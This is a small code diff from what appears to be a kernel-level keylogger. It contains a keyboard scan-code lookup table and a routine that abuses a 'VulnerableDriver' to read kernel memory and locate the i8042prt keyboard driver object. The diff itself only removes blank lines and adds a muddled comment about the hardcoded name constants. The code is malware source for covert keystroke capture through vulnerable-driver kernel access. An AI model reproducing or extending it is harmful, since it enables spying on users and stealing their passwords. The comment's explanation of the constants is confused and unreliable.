@@ -10,8 +10,6 @@ void CustomInitUnicodeString(PUNICODE_STRING DestinationString, PCWSTR SourceStr
 
 
 
-
-
 const char* GetKeyFromScanCode(unsigned short makeCode) {
     static const char* ScanCodeTable[128] = {
         nullptr, "[ESC]", "1", "2", "3", "4", "5", "6", "7", "8", "9", "0", "-", "=", "[BACKSPACE]\n", "[TAB]",
@@ -97,7 +95,7 @@ UINT64 FindDriverObjectDynamically(VulnerableDriver& driver, const kerneloffsets
                 driver.Read(&p1, namePtr + 16, 8);
                 driver.Read(&p2, namePtr + 24, 8);
 
-                if (p1 == 0x0034003000380069ull && p2 == 0x0074007200700032ull) { //i forgot
+                if (p1 == 0x0034003000380069ull && p2 == 0x0074007200700032ull) { //i forgot -- never the one that ends in 69 is equal to i8042prt.  idk the other one sorry
                     i8042Obj = obj; break;
                 }
             }
